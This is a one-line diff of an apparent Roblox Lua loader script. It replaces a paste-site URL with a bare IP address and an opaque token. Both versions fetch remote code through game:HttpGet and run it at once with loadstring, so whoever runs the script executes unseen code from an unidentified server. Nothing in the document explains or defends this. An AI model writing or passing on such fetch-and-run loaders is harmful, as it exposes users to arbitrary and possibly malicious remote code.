@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/LfjUji7BvckCva2f/raw",true))()
+loadstring(game:HttpGet("http://31.172.87.116/niJialzXzFENyyEbEn7bF9f8FOQRo9VS0JuYHU4yQJTqOulc2GGrb8URQX4C0KjYIyFNIg3ikSHwreLB"))()
